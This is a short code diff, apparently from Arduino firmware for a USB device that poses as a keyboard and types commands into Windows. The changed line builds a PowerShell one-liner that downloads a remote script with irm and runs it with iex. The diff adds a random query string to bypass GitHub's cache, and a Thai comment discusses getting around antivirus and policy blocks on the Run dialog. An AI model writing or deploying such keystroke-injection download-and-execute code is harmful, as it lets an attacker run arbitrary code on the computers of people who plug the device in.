@@ -11,7 +11,7 @@
 // ถ้าใส่ทั้งคำสั่งใน Win+R เครื่องที่มี AV/policy จะขึ้น "Windows cannot access the specified device"
 const char PS_LINE[] =
   "[Net.ServicePointManager]::SecurityProtocol='Tls12';"
-  "irm '" SCRIPT_URL "'|iex";
+  "irm \"" SCRIPT_URL "?$(Get-Random)\"|iex";   // random query skips GitHub's ~5 min cache
 
 USBHIDKeyboard Keyboard;
 
